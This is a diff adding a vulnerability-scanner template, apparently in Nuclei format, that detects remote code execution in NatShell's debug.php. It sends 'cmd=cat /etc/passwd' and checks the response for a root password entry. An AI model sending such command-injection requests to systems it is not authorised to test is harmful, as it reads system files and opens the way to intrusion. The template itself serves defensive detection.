@@ -1,0 +1,25 @@
+id: natshell-rce
+info:
+  name: NatShell Debug File - Remote Code Execution
+  severity: critical
+  tags:
+  - natshell
+  - rce
+  - vuln
+requests:
+- method: POST
+  path:
+  - '{{BaseURL}}/debug.php'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - toor:[x*]:0:0
+  - type: status
+    status:
+    - 200
+  body: 'cmd=cat /etc/passwd
+
+    '
